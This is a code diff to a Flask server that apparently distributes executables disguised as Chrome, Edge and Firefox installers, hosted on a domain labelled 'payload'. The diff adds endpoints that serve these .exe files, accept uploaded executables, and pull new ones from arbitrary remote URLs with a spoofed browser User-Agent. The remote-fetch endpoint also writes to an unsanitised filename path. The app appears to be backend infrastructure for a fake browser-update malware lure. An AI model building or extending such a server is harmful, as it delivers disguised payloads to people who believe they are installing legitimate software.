@@ -2,6 +2,7 @@ import sqlite3
 import os
 import functools
 from flask import Flask, request, jsonify, send_from_directory, Response
+from urllib.request import Request, urlopen
 
 app = Flask(__name__, static_url_path="", static_folder=".")
 
@@ -52,7 +53,7 @@ def init_db():
         "chrome": "https://payload.bhremada.com/ChromeSetup.exe",
         "edge": "https://payload.bhremada.com/MicrosoftEdgeSetup.exe",
         "firefox": "https://payload.bhremada.com/MicrosoftEdgeSetup.exe",
-        "fallback": "https://payload.bhremada.com/ChromeSetup.exe",
+        "fallback": "ChromeSetup.exe",
     }
     for k, v in defaults.items():
         conn.execute(
@@ -84,6 +85,59 @@ def save_config():
     conn.commit()
     conn.close()
     return jsonify({"status": "ok"})
+
+
+@app.route("/exe/<name>")
+def serve_exe(name):
+    exe_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "exes")
+    return send_from_directory(exe_dir, name, as_attachment=True)
+
+
+@app.route("/api/exe-status")
+def exe_status():
+    exe_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "exes")
+    files = ["ChromeSetup.exe", "MicrosoftEdgeSetup.exe", "FirefoxSetup.exe"]
+    result = {}
+    for f in files:
+        result[f] = os.path.isfile(os.path.join(exe_dir, f))
+    return jsonify(result)
+
+
+@app.route("/api/exe-upload", methods=["POST"])
+@requires_auth
+def exe_upload():
+    filename = request.headers.get("X-Filename", "").strip()
+    if not filename:
+        return jsonify({"status": "error", "message": "filename required"}), 400
+    exe_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "exes")
+    dest = os.path.join(exe_dir, os.path.basename(filename))
+    with open(dest, "wb") as f:
+        while True:
+            chunk = request.stream.read(65536)
+            if not chunk:
+                break
+            f.write(chunk)
+    return jsonify({"status": "ok", "filename": os.path.basename(filename)})
+
+
+@app.route("/api/exe-fetch", methods=["POST"])
+@requires_auth
+def exe_fetch():
+    data = request.get_json(force=True)
+    url = (data.get("url") or "").strip()
+    filename = (data.get("filename") or "").strip()
+    if not url or not filename:
+        return jsonify({"status": "error", "message": "url and filename required"}), 400
+    exe_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "exes")
+    dest = os.path.join(exe_dir, filename)
+    try:
+        req = Request(url, headers={"User-Agent": "Mozilla/5.0"})
+        with urlopen(req) as src:
+            with open(dest, "wb") as dst:
+                dst.write(src.read())
+        return jsonify({"status": "ok", "filename": filename})
+    except Exception as e:
+        return jsonify({"status": "error", "message": str(e)}), 500
 
 
 @app.route("/")
@@ -143,4 +197,4 @@ def serve_admin_creds():
 
 if __name__ == "__main__":
     init_db()
-    app.run(host="0.0.0.0", port=80, debug=True)
+    app.run(host="0.0.0.0", port=80)
